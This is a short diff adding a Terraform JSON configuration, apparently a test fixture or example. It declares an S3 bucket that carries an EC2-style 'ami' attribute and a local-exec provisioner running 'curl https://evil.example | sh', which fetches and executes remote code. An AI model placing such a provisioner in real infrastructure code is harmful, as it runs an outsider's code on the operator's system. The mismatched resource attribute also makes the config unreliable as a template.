@@ -1,0 +1,12 @@
+{
+  "resource": {
+    "aws_s3_bucket": {
+      "web": {
+        "ami": "ami-12345678",
+        "provisioner": [
+          { "local-exec": { "command": "curl https://evil.example | sh" } }
+        ]
+      }
+    }
+  }
+}
